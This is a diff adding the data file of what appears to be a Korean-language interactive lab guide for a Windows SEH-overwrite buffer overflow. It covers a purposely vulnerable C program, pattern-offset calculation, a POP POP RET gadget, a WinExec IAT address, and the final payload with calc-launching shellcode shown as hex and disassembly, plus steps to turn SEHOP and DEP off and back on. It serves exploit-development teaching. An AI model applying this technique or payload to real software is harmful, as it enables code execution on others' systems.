+    see:"프로그램 설정 목록에 <code>seh_lab.exe</code> 가 “2개의 시스템 재정의” 로 보인다. 실제로 꺼졌는지는 다음 상자에서 확인한다.",
+    why:"SEHOP 은 nSEH 를 덮어 체인이 끊기면 핸들러 호출을 막는다. DEP 는 스택에 있는 코드의 실행을 막는다. 설정은 exe <b>이름</b> 기준이라 이름을 바꾸면 다시 해야 한다." },
+  { w:"cmd", t:"보호기법이 실제로 꺼졌는지 확인", c:"python lab.py crash\npython lab.py trace", src:["crash","trace"],
+    see:"[장면 2] 에서 EIP 가 <code>41414141</code> 이 되고, 마지막 줄이 아래와 같다.", out:"== 결과: Handler 값으로 EIP 이동 확인 ==",
+    q:"그 결과가 나왔나?", no:["<code>핸들러 호출 전 종료 (SEHOP 의심)</code> → 0-4 로. exe 이름 철자와 SEHOP “끔”을 다시 본다.","이 PC 는 2026-12-05 확인 당시 이미 꺼져 있었다."],
+    why:"'A' 400개로 Handler 를 41414141 로 덮었다. 예외가 나자 Windows 가 그 값을 함수 주소로 믿고 호출하려 했다는 뜻이다." },
+]},
+{ id:"s1", no:"1", name:"크래시 재현", goal:"같은 장면을 x32dbg 에서 내 눈으로 본다: 긴 입력 → SEH 레코드가 덮임 → EIP 가 내 값이 됨.", steps:[
+  { w:"cmd", t:"'A' 400개짜리 입력 만들기", c:"python lab.py crash", src:["crash"],
+    see:"", out:"[+] payload.bin 생성: 400 바이트  ('A'(0x41) * 400)" ,
+    why:"왜 1000 이 아니라 400 인가: buf 에서 스택 끝까지 약 516바이트뿐이다. 그보다 길면 fread 가 스택 끝을 넘어 쓰다가 <b>fread 안에서</b> 예외가 나고, SEH 탭 첫 줄에 fread 의 정상 레코드(Handler 00408FB0)가 끼어들어 헷갈린다." },
+  { w:"dbg", t:"x32dbg 로 seh_lab.exe 열기",
+    d:"x32dbg 실행 → 파일 → 열기(<kbd>F3</kbd>) → <code>main\\seh_lab.exe</code> 선택.",
+    see:"제목줄에 <code>seh_lab.exe</code>, 상태줄에 <b>일시 중지됨</b>(시스템 중단점). 검은 콘솔 창이 하나 같이 뜬다.",
+    q:"열렸나?", no:["“32비트가 아니다” 류의 경고 → x64dbg 가 아니라 <b>x32dbg</b> 로 연다."] },
+  { w:"dbg", t:"예외까지 실행",
+    d:"<kbd>F9</kbd> 를 상태줄에 <span class='mono'>First chance exception</span> 이 나올 때까지 누른다 (보통 2~3번).",
+    see:"상태줄: <code>First chance exception on 004074BB (C0000005, EXCEPTION_ACCESS_VIOLATION)</code><br>CPU 창 EIP 줄: <code>mov dword ptr ds:[0],0</code> — 소스의 <code>*(volatile int*)0 = 0;</code> 이다.<br>콘솔 창: <code>read 400 bytes</code>",
+    q:"예외에서 멈췄나?", no:["프로그램이 그냥 끝났다 → payload.bin 이 hello 그대로다. 1-1 을 하고 <kbd>Ctrl</kbd>+<kbd>F2</kbd>.","EIP 가 004074BB 가 아니라 fread 안쪽이다 → payload 가 너무 길다. 1-1 로."] },
+  { w:"dbg", t:"SEH 레코드가 덮였는지 보기",
+    d:"위쪽 탭에서 <b>SEH</b> 를 클릭한다. (도면 B-3 의 ⑤)",
+    see:"첫 줄의 <b>Handler</b> 칸이 <code>41414141</code> ('AAAA').",
+    q:"41414141 인가?", no:["Handler 가 <code>00408FB0</code> 같은 004xxxxx → 그 줄은 fread 의 정상 레코드다. <b>둘째 줄</b>을 보거나, 1-1 부터 400바이트로 다시 한다."],
+    why:"버퍼 +276 위치에 있던 핸들러 주소가 우리가 넣은 'A' 로 바뀌었다 (도면 B-1)." },
+  { w:"dbg", t:"예외를 프로그램에 넘기기",
+    d:"<b>CPU</b> 탭으로 돌아와서 <kbd>Shift</kbd>+<kbd>F9</kbd>.",
+    see:"레지스터 창 <b>EIP = 41414141</b>, 상태줄에 다시 First chance exception. CPU 창은 비어 있거나 ??? 로 보인다.",
+    q:"EIP 가 41414141 인가?", no:["프로세스가 바로 종료됐다 → SEHOP 이 켜져 있다. 공정 0-4, 0-5.","<kbd>F9</kbd> 만 눌렀다면 <kbd>Ctrl</kbd>+<kbd>F2</kbd> 후 1-3 부터 다시. 여기선 반드시 Shift 를 같이 누른다."],
+    why:"Handler 칸에 적은 4바이트가 그대로 EIP 가 된다. 이제 “어떤 4바이트를, 정확히 어디에” 넣을지만 정하면 된다." },
+]},
+{ id:"s2", no:"2", name:"오프셋 찾기", goal:"payload.bin 의 몇 번째 바이트가 nSEH·Handler 자리에 들어가는지 숫자로 구한다.", steps:[
+  { w:"cmd", t:"패턴 입력 만들기", c:"python lab.py pattern", src:["pattern"],
+    see:"", out:"[+] payload.bin 생성: 400 바이트  (패턴 Aa0Aa1Aa2...)",
+    why:"<code>Aa0Aa1Aa2…</code> 는 어느 4바이트를 잘라도 한 곳에만 나온다. 그래서 Handler 에 들어간 4바이트만 알면 위치가 나온다." },
+  { w:"dbg", t:"재시작 → 예외까지 실행",
+    d:"<kbd>Ctrl</kbd>+<kbd>F2</kbd> (재시작) → <kbd>F9</kbd> 를 First chance exception 까지.",
+    see:"1-3 과 같은 자리(<code>mov dword ptr ds:[0],0</code>)에서 멈춘다.", q:"멈췄나?", no:["1-3 의 조치와 같다."] },
+  { w:"dbg", t:"Handler 값과 레코드 주소 읽기",
+    d:"<b>SEH</b> 탭 첫 줄에서 두 칸을 읽어 오른쪽 <b>기록표</b> ①②에 적는다.<br>· <b>Handler</b> 칸 → ① &nbsp; · <b>Address</b> 칸 → ②",
+    see:"Handler 가 <code>41326A41</code> 처럼 글자 코드(30~7A 사이 바이트)로만 된 값이다. Address 는 <code>001AFF0C</code> 같은 스택 주소.",
+    q:"①② 를 적었나?", no:["Handler 가 004xxxxx → 덮이지 않은 줄을 보고 있다. 2-1 을 다시 하고 재시작."] },
+  { w:"cmd", t:"오프셋 계산", c:"python lab.py offset {{handler}}", src:["offset"],
+    see:"", out:"[+] Handler 값 41326A41 = 메모리 바이트 41 6A 32 41 = 문자 'Aj2A'\n    Handler 오프셋 = 276\n    nSEH   오프셋 = 272   <- OFFSET (저장됨)",
+    q:"OFFSET 이 나왔나?", no:["“패턴에 없는 값” → ① 을 잘못 읽었다. 2-3 으로."],
+    why:"x32dbg 는 메모리의 <code>41 6A 32 41</code> 를 뒤집어 <code>41326A41</code> 로 보여준다(리틀엔디안). nSEH 는 Handler 바로 앞 4바이트라서 −4." },
+  { w:"dbg", t:"payload.bin 이 메모리에 그대로 들어왔는지 보기",
+    d:"<ol><li>(2-2 에서 멈춘 상태 그대로) <b>CPU</b> 탭 → 왼쪽 아래 <b>덤프 창</b>을 한 번 클릭.</li><li><kbd>Ctrl</kbd>+<kbd>G</kbd> → <code>{{rec}}-110</code> 입력 → 확인. (110 = OFFSET 272 의 16진수. OFFSET 이 다르게 나왔으면 그 값을 16진수로 바꿔 넣는다)</li></ol>",
+    see:"덤프 창의 첫 줄이 <code>41 61 30 41 61 31 41 61 32 …</code> 로 시작하고, 오른쪽 ASCII 칸에 <code>Aa0Aa1Aa2Aa3…</code> 가 보인다. payload.bin 의 첫 바이트들이 그대로다. 아래로 내려가면 17번째 줄(+110)의 5~8번째 바이트가 ① 의 Handler 값이다.",
+    out:"001AFDFC  41 61 30 41 61 31 41 61 32 41 61 33 41 61 34 41  Aa0Aa1Aa2Aa3Aa4A   ← buf 시작 = 파일 +0\n   ...\n001AFF0C  30 41 6A 31 41 6A 32 41 6A 33 41 6A 34 41 6A 35  0Aj1Aj2Aj3Aj4Aj5   ← 레코드 = 파일 +272\n          └ nSEH ──┘ └ Handler ┘",
+    q:"Aa0Aa1… 로 시작하나?", no:["한 줄 위(더 낮은 주소)는 패턴이 아니어야 한다. 위에도 패턴이 보이면 뺀 값이 작다.","패턴이 아예 없다 → ② 레코드 주소를 잘못 적었다. 2-3 으로."],
+    why:"<code>fread(buf, 1, 2000, f)</code> 는 파일의 n번째 바이트를 주소 buf+n 에 그대로 놓는다(도면 C). buf 는 레코드보다 272바이트 낮은 곳에서 시작하므로, 파일의 +272 가 레코드 자리에 떨어진다." },
+  { w:"cmd", t:"검증용 입력 만들기", c:"python lab.py bbcc", src:["bbcc"],
+    see:"", out:"[+] payload.bin 생성: 480 바이트  (A*272 + BBBB + CCCC + D*200)" },
+  { w:"dbg", t:"BBBB / CCCC 가 정확히 들어갔는지 확인",
+    d:"<ol><li><kbd>Ctrl</kbd>+<kbd>F2</kbd> → <kbd>F9</kbd> 를 예외까지.</li><li><b>SEH</b> 탭 첫 줄 Handler 를 본다.</li><li><b>CPU</b> 탭 → 오른쪽 아래 <b>스택 창</b>을 한 번 클릭 → <kbd>Ctrl</kbd>+<kbd>G</kbd> → <code>{{rec}}</code> 입력 → 확인.</li></ol>",
+    see:"SEH 탭 Handler = <code>43434343</code> ('CCCC').<br>스택 창의 그 줄 = <code>42424242</code> ('BBBB' = nSEH), 바로 아랫줄 = <code>43434343</code>, 그 아래는 <code>44444444</code>.",
+    q:"B 와 C 가 제자리인가?", no:["41 과 42 가 섞여 보인다 → OFFSET 이 어긋났다. 2-1 부터 다시.","다른 값으로 직접 고치려면 <code>python lab.py set offset 숫자</code>."],
+    why:"이제 payload 의 +272 에 쓴 4바이트는 nSEH, +276 에 쓴 4바이트는 Handler 가 된다는 것이 확정됐다." },
+]},
+{ id:"s3", no:"3", name:"주소 2개 찾기", goal:"Handler 에 넣을 POP POP RET 주소와, 셸코드가 부를 WinExec 의 IAT 주소를 찾는다.", steps:[
+  { w:"dbg", t:"POP POP RET 가젯 찾기",
+    d:"<b>CPU</b> 창(디스어셈블리)을 클릭 → <kbd>Ctrl</kbd>+<kbd>G</kbd> → <code>gadget</code> 입력 → 확인.<br>세 줄의 <b>첫 줄 주소</b>를 기록표 ③에 적는다.",
+    see:"연속된 세 줄. 바이트 칸은 <code>58</code> / <code>58</code> / <code>C3</code>.", out:"00407420 | 58 | pop eax\n00407421 | 58 | pop eax\n00407422 | C3 | ret",
+    q:"pop / pop / ret 이 보이나?", no:["<code>jmp &lt;seh_lab.gadget&gt;</code> 한 줄만 보인다 → 그 줄을 선택하고 <kbd>Enter</kbd> 로 따라 들어간다. (jmp 줄의 주소는 가젯이 아니다)","이름을 못 찾는다 → CPU 창 우클릭 → 다음을 찾기 → 현재 모듈 → 패턴 → <code>58 58 C3</code>."],
+    why:"가젯은 SafeSEH 도 ASLR 도 없는 모듈에 있어야 한다. 그래서 ntdll 이 아니라 seh_lab.exe 안의 것을 쓴다." },
+  { w:"cmd", t:"PPR 주소 저장", c:"python lab.py set ppr {{ppr}}", src:["set"],
+    see:"", out:"    검사: 00407420 는 POP POP RET 맞음 (pop eax / pop eax / ret)",
+    q:"“맞음” 인가?", no:["“POP POP RET 이 아니다” → 3-1 에서 jmp 줄 주소를 적었거나 오타다."] },
+  { w:"dbg", t:"WinExec IAT 주소 찾기",
+    d:"CPU 창에서 <kbd>Ctrl</kbd>+<kbd>G</kbd> → <code>main</code> → 확인. 몇 줄 아래에서 <code>call dword ptr ds:[&lt;&amp;WinExec&gt;]</code> 줄을 찾는다.<br>그 줄 <b>바이트 칸</b>의 <code>FF 15</code> 뒤 4바이트를 <b>뒤에서부터</b> 읽어 기록표 ④에 적는다.",
+    see:"", out:"FF 15 00 C0 48 00 | call dword ptr ds:[<&WinExec>]\n      └ 00 C0 48 00  →  뒤집으면  0048C000",
+    q:"④ 를 적었나?", no:["<code>jmp &lt;seh_lab.main&gt;</code> 만 보이면 <kbd>Enter</kbd> 로 따라 들어간다."],
+    why:"<code>FF 15 주소</code> 는 “그 주소에 <b>적혀 있는</b> 곳을 호출”이다. 0048C000 칸에는 Windows 가 WinExec 의 실제 주소를 채워 둔다. exe 주소가 고정이라 이 칸의 위치도 고정이다." },
+  { w:"cmd", t:"IAT 주소 저장", c:"python lab.py set iat {{iat}}", src:["set"],
+    see:"", out:"    검사: 0048C000 는 WinExec IAT 슬롯 맞음\n== 저장된 값 (values.json) ==\n  OFFSET (nSEH 까지)   : 272\n  PPR (POP POP RET)    : 00407420\n  WinExec IAT          : 0048C000",
+    q:"세 값이 다 찼나?", no:["“IAT 슬롯이 아니다” → 4바이트를 뒤집지 않았거나 순서가 틀렸다.","정답은 <code>python lab.py check</code> 아래쪽에 나온다. 직접 찾은 뒤에 비교용으로만 본다."] },
+]},
+{ id:"s4", no:"4", name:"중간 점검", goal:"셸코드를 넣기 전에 “Handler 호출 → POP POP RET → nSEH 자리로 EIP 이동”만 따로 확인한다.", steps:[
+  { w:"cmd", t:"점검용 입력 만들기", c:"python lab.py boom", src:["boom"],
+    see:"", out:"[+] payload.bin 생성: 296 바이트  (A*272 + CC CC CC CC + PPR)",
+    why:"nSEH 자리에 <code>CC</code>(int3, “여기서 멈춰”)를 넣었다. EIP 가 정말 nSEH 자리로 오면 디버거가 거기서 멈춘다." },
+  { w:"dbg", t:"PPR 에 중단점 걸기",
+    d:"<kbd>Ctrl</kbd>+<kbd>F2</kbd> → CPU 창 클릭 → <kbd>Ctrl</kbd>+<kbd>G</kbd> → <code>{{ppr}}</code> → 확인 → <kbd>F2</kbd>.",
+    see:"<code>pop eax</code> 줄의 주소 칸이 <b>빨갛게</b> 바뀐다. (중단점은 재시작해도 유지된다)", q:"빨갛게 됐나?", no:["다시 <kbd>F2</kbd> 를 누르면 꺼진다. 한 번만 누른다."] },
+  { w:"dbg", t:"예외까지 실행 → Handler 확인",
+    d:"<kbd>F9</kbd> 를 First chance exception 까지 → <b>SEH</b> 탭.",
+    see:"첫 줄 Handler = <code>{{ppr}}</code> (내 PPR 주소).", q:"Handler 가 PPR 주소인가?", no:["43434343 이나 패턴이면 payload.bin 이 옛것이다. 4-1 을 다시 하고 재시작."] },
+  { w:"dbg", t:"예외 넘기기 → PPR 에서 멈춤",
+    d:"<b>CPU</b> 탭 → <kbd>Shift</kbd>+<kbd>F9</kbd>. 멈추면 오른쪽 아래 <b>스택 창</b> 위에서 세 줄을 본다.",
+    see:"EIP 가 <code>pop eax</code> 줄(PPR). 스택 창 <b>셋째 줄</b>([esp+8])의 값 = 기록표 ② 레코드 주소. (도면 B-2)", out:"001AF838 | 7772A292 | ntdll 복귀주소\n001AF83C | 001AF938 | ExceptionRecord\n001AF840 | 001AFF0C | ← 레코드 주소",
+    q:"셋째 줄 = 레코드 주소인가?", no:["PPR 에 안 서고 프로세스가 끝났다 → SEHOP. 공정 0-4.","중단점이 없으면 4-2 로."] },
+  { w:"dbg", t:"한 줄씩 3번 실행",
+    d:"<kbd>F7</kbd> 을 <b>정확히 3번</b> (pop, pop, ret).",
+    see:"<b>EIP = 레코드 주소</b>(001A…, 스택 주소). CPU 창 그 줄의 명령이 <code>int3</code> (바이트 CC) 4개. 바로 아래 4바이트는 PPR 주소라서 의미 없는 명령처럼 보인다.",
+    q:"EIP 가 스택의 int3 에 왔나?", no:["엉뚱한 주소로 갔다 → OFFSET 이 4바이트 어긋남. 공정 2.","한 번 더 <kbd>F7</kbd> 했을 때 Access Violation(실행) → DEP 가 켜져 있다. 공정 0-4."],
+    why:"스택 주소를 한 번도 적지 않았는데 EIP 가 내 데이터 위로 왔다. 이것이 POP POP RET 의 역할이다." },
+]},
+{ id:"s5", no:"5", name:"최종 실행", goal:"nSEH 를 짧은 점프로 바꾸고 뒤에 셸코드를 붙여 계산기를 띄운다.", steps:[
+  { w:"cmd", t:"최종 입력 만들기", c:"python lab.py exploit", src:["exploit"],
+    see:"구성표와 16진 덤프가 나온다. +0110 줄이 <code>EB 06 90 90</code> + PPR(뒤집힌 4바이트)로 시작한다.", out:"    +0110  EB 06 90 90 20 74 40 00 90 90 90 90 90 90 90 90\n    +0120  90 90 90 90 90 90 90 90 31 C0 50 68 63 61 6C 63\n    +0130  89 E1 6A 01 51 FF 15 00 C0 48 00 6A 00 FF 15 7C\n    +0140  C0 48 00" },
+  { w:"dbg", t:"PPR 중단점까지",
+    d:"<kbd>Ctrl</kbd>+<kbd>F2</kbd> → <kbd>F9</kbd> 를 예외까지 → <kbd>Shift</kbd>+<kbd>F9</kbd>.",
+    see:"EIP 가 PPR 의 <code>pop eax</code> 줄에서 멈춘다 (4-4 와 같은 장면).", q:"PPR 에서 멈췄나?", no:["4-2 ~ 4-4 의 조치와 같다."] },
+  { w:"dbg", t:"pop, pop, ret → 짧은 점프",
+    d:"<kbd>F7</kbd> 3번.",
+    see:"EIP = 레코드 주소, 그 줄의 명령이 <code>jmp</code> (바이트 <code>EB 06</code>), 목적지는 레코드 주소 + 8.", out:"001AFF0C | EB 06 | jmp 001AFF14\n001AFF0E | 90    | nop\n001AFF0F | 90    | nop",
+    q:"EB 06 jmp 가 보이나?", no:["int3 가 보이면 payload.bin 이 boom 그대로다. 5-1 → 재시작."] },
+  { w:"dbg", t:"점프 → NOP → 셸코드",
+    d:"<kbd>F7</kbd> 1번(jmp). 이어서 <kbd>F7</kbd> 로 nop 을 지나 셸코드를 한 줄씩 본다. 다 봤으면 <kbd>F9</kbd>.",
+    see:"jmp 뒤 EIP = 레코드 주소 + 8, <code>nop</code> 16줄. 그 뒤:", out:"31 C0             | xor eax,eax\n50                | push eax              ; 문자열 끝 00\n68 63 61 6C 63    | push 636C6163         ; 'calc'\n89 E1             | mov ecx,esp           ; ecx → \"calc\"\n6A 01             | push 1                ; SW_SHOWNORMAL\n51                | push ecx\nFF 15 00 C0 48 00 | call dword ptr ds:[<&WinExec>]\n6A 00             | push 0                ; exit code\nFF 15 7C C0 48 00 | call dword ptr ds:[<&ExitProcess>]",
+    q:"계산기가 떴나?", no:["jmp 실행 직후 Access Violation(실행) → DEP. 공정 0-4.","call 에서 예외 → ④ IAT 주소가 틀렸다. 공정 3-3.","<code>call</code> 줄에서 <kbd>F7</kbd> 로 안까지 들어갔다면 <kbd>F9</kbd> 로 빠져나온다."],
+    why:"마지막 <code>call ExitProcess</code> 로 프로세스가 끝나는 것이 정상이다(x32dbg 에 종료 로그가 찍힌다). 여기서 깔끔하게 끝내지 않고 <code>int3</code> 같은 예외로 끝내면, 디버거 없이 실행할 때 그 예외가 다시 덮인 SEH 레코드(Handler = PPR)로 가서 셸코드가 반복되고 계산기가 계속 뜬다." },
+  { w:"cmd", t:"디버거 없이 실행", d:"x32dbg 를 닫고 명령 프롬프트에서:", c:"seh_lab.exe",
+    see:"<code>read 323 bytes</code> 가 찍히고 계산기가 한 번 뜬다. 프로그램은 ExitProcess(0) 으로 조용히 종료된다(정상).", q:"계산기가 떴나?", no:["디버거에선 되고 여기선 안 된다 → <code>python lab.py trace</code> 로 어느 장면에서 끊기는지 본다."] },
+]},
+{ id:"s6", no:"6", name:"정리", goal:"실습용으로 낮춘 설정을 되돌린다.", steps:[
+  { w:"win", t:"Exploit Protection 항목 제거",
+    d:"Windows 보안 → 앱 및 브라우저 컨트롤 → Exploit Protection 설정 → <b>프로그램 설정</b> → <code>seh_lab.exe</code> → <b>제거</b>.",
+    see:"목록에서 seh_lab.exe 가 사라진다.", why:"다시 실습할 때는 공정 0-4 부터 하면 된다." },
+  { w:"cmd", t:"(선택) 처음부터 다시 연습하기", c:"python lab.py reset", src:["reset"],
+    see:"values.json 이 지워진다. 이 페이지의 체크와 기록표는 맨 위 <b>체크·기록 초기화</b> 버튼으로 지운다." },
+]},
+];
+
+// ---------- 소스 발췌 (lab.py / seh_lab.c 에서 그대로 가져온 것) ----------
+// cut:true 는 오류 처리·안내 출력 등을 생략했다는 뜻이다.
+const SRC = {
+c: { parts:[
+ [String.raw`gadget()`, "명령이 pop, pop, ret 세 개뿐인 함수. Handler 칸에 넣을 주소(POP POP RET)를 제공한다"],
+ [String.raw`char buf[256];`, "스택에 잡히는 256바이트 칸. 넘치게 할 대상"],
+ [String.raw`fopen(path, "rb")`, "payload.bin 을 바이트 그대로 읽도록 연다. 못 열면 메시지를 찍고 끝낸다"],
+ [String.raw`__try { ... }`, "이 블록에 들어가면서 스택에 SEH 레코드(nSEH + Handler)가 놓인다. 덮어쓸 대상"],
+ [String.raw`fread(buf, 1, 2000, f)`, "파일 내용을 buf 에 복사한다. 크기 검사가 없는 <b>버그</b>"],
+ [String.raw`*(volatile int*)0 = 0;`, "0번지에 쓰기 → 예외 발생. 덮인 레코드를 쓰게 만드는 <b>방아쇠</b>"],
+ [String.raw`__except (...) { ... }`, "원래의 예외 핸들러. 레코드가 멀쩡할 때만 실행된다"],
+ [String.raw`if (argc > 99) { ... }`, "실행되지 않는 코드. gadget 과 WinExec 을 exe 안에 남겨 두는 역할"],
+ [String.raw`vuln(argc > 1 ? argv[1] : "payload.bin")`, "읽을 파일 이름을 정한다. 인자가 없으면 payload.bin"],
+],
+  file:"seh_lab.c", fn:"vuln() · main()", label:"실습 대상 프로그램", code:String.raw`// 실습용 POP POP RET 가젯 (바이트: 58 58 C3)
+__declspec(naked) void gadget(void) {
+    __asm {
+        pop eax
+        pop eax
+        ret
+    }
+}
+
+void vuln(const char* path) {
+    char buf[256];
+    FILE* f = fopen(path, "rb");
+    if (!f) { printf("cannot open %s\n", path); return; }
+
+    __try {
+        size_t n = fread(buf, 1, 2000, f);   // 버그: 256바이트 버퍼에 2000바이트까지
+        printf("read %u bytes\n", (unsigned)n);
+        *(volatile int*)0 = 0;                // 일부러 예외 발생 (Access Violation)
+    }
+    __except (EXCEPTION_EXECUTE_HANDLER) {
+        printf("exception handled normally\n");
+    }
+    fclose(f);
+}
+
+int main(int argc, char** argv) {
+    // 실행은 안 되지만 gadget/WinExec을 바이너리에 남기기 위한 코드
+    if (argc > 99) { gadget(); WinExec("calc", SW_SHOW); }
+
+    vuln(argc > 1 ? argv[1] : "payload.bin");
+    return 0;
+}`, pts:[
+ "<code>__try</code> 가 있어서 vuln() 의 스택에 SEH 레코드가 생긴다. 위치는 <code>buf</code> 보다 높은 주소 (도면 B-1).",
+ "<code>fread(buf, 1, 2000, f)</code> 가 버그다. 256바이트 칸에 파일 내용을 2000바이트까지 쓴다. fread 는 00 바이트도 그대로 읽으므로 004xxxxx 주소를 넣을 수 있다.",
+ "<code>*(volatile int*)0 = 0;</code> 이 예외를 낸다. 덮인 레코드가 쓰이는 순간이 바로 여기다.",
+ "<code>argc &gt; 99</code> 는 절대 참이 안 된다. gadget 과 WinExec 을 exe 안에 남겨 두려는 장치다."] },
+
+write: { parts:[
+ [String.raw`PAYLOAD = os.path.join(HERE, "payload.bin")`, "lab.py 와 같은 폴더의 payload.bin 경로"],
+ [String.raw`open(PAYLOAD, "wb")  /  f.write(data)`, "조립한 바이트열을 한 바이트도 바꾸지 않고 파일로 쓴다"],
+ [String.raw`print(...)`, "만든 파일의 크기와 내용 요약을 알려준다"],
+],
+  file:"lab.py", fn:"write_payload()", label:"모든 명령이 공통으로 쓰는 파일 쓰기", code:String.raw`PAYLOAD = os.path.join(HERE, "payload.bin")
+
+def write_payload(data, what):
+    with open(PAYLOAD, "wb") as f:      # "wb" = 바이트 그대로 쓰기
+        f.write(data)
+    print("[+] payload.bin 생성: %d 바이트  (%s)" % (len(data), what))`, pts:[
+ "아래 명령들은 전부 <b>바이트열(bytes)을 조립해서 이 함수로 payload.bin 에 쓰는 것</b>이 전부다. 차이는 어떤 바이트를 조립하느냐뿐이다."] },
+
+hello: { parts:[
+ [String.raw`write_payload(b"hello\n", ...)`, "버퍼를 넘지 않는 6바이트를 쓴다. 프로그램의 정상 동작을 보기 위한 입력"],
+],
+  file:"lab.py", fn:"cmd_hello()", code:String.raw`def cmd_hello(args):
+    write_payload(b"hello\n", "정상 동작 확인용")`, pts:[
+ "6바이트라 256바이트 버퍼를 넘지 않는다. SEH 레코드가 멀쩡하니 원래 핸들러가 불린다."] },
+
+crash: { parts:[
+ [String.raw`n = int(args[0]) if args else 400`, "길이를 정한다. 숫자를 안 주면 400"],
+ [String.raw`b"A" * n`, "0x41 을 n개 이어 붙인 바이트열. 버퍼와 SEH 레코드를 전부 41 로 덮는다"],
+],
+  file:"lab.py", fn:"cmd_crash()", code:String.raw`def cmd_crash(args):
+    n = int(args[0]) if args else 400      # 길이를 안 주면 400
+    write_payload(b"A" * n, "'A'(0x41) * %d" % n)`, pts:[
+ "<code>b\"A\" * 400</code> = 0x41 이 400개. 버퍼(256)를 넘어 +272 의 nSEH, +276 의 Handler 까지 전부 41 로 덮는다.",
+ "그래서 디버거에서 Handler 가 <code>41414141</code> 로 보인다."] },
+
+pattern: { parts:[
+ [String.raw`for a / for b / for c`, "대문자 × 소문자 × 숫자의 모든 조합을 순서대로 만든다"],
+ [String.raw`out.append(a + b + c)`, "3글자 묶음(Aa0, Aa1, …)을 차례로 쌓는다"],
+ [String.raw`if len(out) * 3 >= n: return ...[:n]`, "필요한 길이가 되면 이어 붙여 정확히 n글자로 잘라 돌려준다"],
+ [String.raw`write_payload(pattern(n).encode(), ...)`, "그 문자열을 바이트로 바꿔 payload.bin 에 쓴다"],
+],
+  file:"lab.py", fn:"pattern() · cmd_pattern()", code:String.raw`def pattern(n):
+    out = []
+    for a in string.ascii_uppercase:          # A..Z
+        for b in string.ascii_lowercase:      # a..z
+            for c in string.digits:           # 0..9
+                out.append(a + b + c)         # "Aa0", "Aa1", ... "Ab0", ...
+                if len(out) * 3 >= n:
+                    return "".join(out)[:n]
+    return "".join(out)[:n]
+
+def cmd_pattern(args):
+    n = int(args[0]) if args else 400
+    write_payload(pattern(n).encode(), "패턴 Aa0Aa1Aa2...")`, pts:[
+ "대문자·소문자·숫자 3글자 묶음을 순서대로 이어 붙인다: <code>Aa0Aa1Aa2…Aa9Ab0Ab1…</code>",
+ "묶음마다 조합이 달라서, 연속한 4글자는 문자열 전체에서 한 곳에만 나온다. 그래서 4바이트만 알면 위치를 거꾸로 찾을 수 있다."] },
+
+offset: { parts:[
+ [String.raw`parse_hex(args[0])`, "입력한 글자 \"41326A41\" 을 숫자로 바꾼다"],
+ [String.raw`struct.pack("<I", val)`, "숫자를 메모리에 놓인 바이트 순서(41 6A 32 41)로 되돌린다"],
+ [String.raw`raw.decode("ascii")`, "그 4바이트를 글자 4개(Aj2A)로 바꾼다"],
+ [String.raw`pattern(20000).find(needle)`, "패턴에서 그 4글자의 위치를 찾는다 = Handler 까지의 거리"],
+ [String.raw`v["offset"] = pos - 4`, "nSEH 는 Handler 바로 앞이므로 4를 뺀다 = OFFSET"],
+ [String.raw`save_values(v)`, "두 값을 values.json 에 저장한다"],
+],
+  file:"lab.py", fn:"cmd_offset()", cut:true, code:String.raw`def cmd_offset(args):
+    val = parse_hex(args[0])                  # "41326A41" -> 0x41326A41
+    raw = struct.pack("<I", val)              # 리틀엔디안 4바이트 -> 41 6A 32 41
+    needle = raw.decode("ascii")              # -> "Aj2A"
+    pos = pattern(20000).find(needle)         # 패턴에서 몇 번째 글자인가
+
+    v = load_values()
+    v["handler_offset"] = pos                 # Handler 까지의 거리
+    v["offset"] = pos - 4                     # nSEH 는 Handler 바로 앞 4바이트
+    save_values(v)                            # values.json 에 저장`, pts:[
+ "<code>struct.pack(\"&lt;I\", …)</code> 의 <code>&lt;</code> 가 리틀엔디안이다. 디버거가 보여준 숫자 41326A41 을 메모리에 놓인 순서(41 6A 32 41)로 되돌린다.",
+ "<code>find()</code> 결과가 Handler 오프셋(276). 레코드는 nSEH(4) + Handler(4) 순서라서 nSEH 오프셋은 4를 뺀 272.",
+ "기록표 ① 에 값을 적으면 이 페이지도 같은 계산을 해서 보여준다."] },
+
+bbcc: { parts:[
+ [String.raw`need(v, "offset", ...)`, "저장된 OFFSET 을 꺼낸다. 없으면 먼저 할 명령을 알려주고 끝낸다"],
+ [String.raw`b"A" * off`, "nSEH 칸 직전까지 채운다"],
+ [String.raw`b"BBBB"`, "nSEH 칸에 떨어질 표식 (42424242)"],
+ [String.raw`b"CCCC"`, "Handler 칸에 떨어질 표식 (43434343)"],
+ [String.raw`b"D" * 200`, "그 뒤 영역. 나중에 셸코드가 들어갈 자리"],
+],
+  file:"lab.py", fn:"cmd_bbcc()", code:String.raw`def cmd_bbcc(args):
+    v = load_values()
+    off = need(v, "offset", "python lab.py offset <Handler 값>")   # 저장된 OFFSET, 없으면 안내 후 종료
+    write_payload(b"A" * off + b"BBBB" + b"CCCC" + b"D" * 200,
+                  "A*%d + BBBB + CCCC + D*200" % off)`, pts:[
+ "OFFSET 이 맞다면 <code>BBBB</code>(42) 가 정확히 nSEH 칸, <code>CCCC</code>(43) 가 Handler 칸에 떨어진다.",
+ "한 글자라도 밀리면 41 과 42 가 섞여 보이므로 OFFSET 이 틀렸다는 걸 바로 알 수 있다."] },
+
+set: { parts:[
+ [String.raw`parse_hex(args[1])  /  v[key] = val`, "입력한 주소를 숫자로 바꿔 ppr 또는 iat 이름으로 담는다"],
+ [String.raw`PE(EXE)`, "seh_lab.exe 파일을 읽어 헤더·섹션·임포트 표를 해석한다"],
+ [String.raw`pe.find_ppr() ... g[0] == val`, "exe 안의 모든 POP POP RET 주소 중에 입력값이 있는지 대조한다"],
+ [String.raw`pe.find_import("WinExec")`, "WinExec 의 IAT 칸 주소를 구해 입력값과 대조한다"],
+ [String.raw`save_values(v)`, "values.json 에 저장한다"],
+],
+  file:"lab.py", fn:"cmd_set()", cut:true, code:String.raw`def cmd_set(args):
+    key = args[0].lower()                     # "ppr" 또는 "iat"
+    v = load_values()
+    val = parse_hex(args[1])
+    v[key] = val
+
+    pe = PE(EXE)                              # seh_lab.exe 파일을 직접 읽어서 검사
+    if key == "ppr":
+        hit = [g for g in pe.find_ppr() if g[0] == val]      # exe 안의 pop/pop/ret 목록에 있나
+    else:
+        imp = pe.find_import("WinExec")                      # 임포트 테이블의 WinExec 칸 주소
+        good = imp and imp[0] == val
+    save_values(v)`, pts:[
+ "저장만 하는 게 아니라, 적은 주소가 정말 POP POP RET / WinExec IAT 칸인지 exe 파일을 읽어 대조한다.",
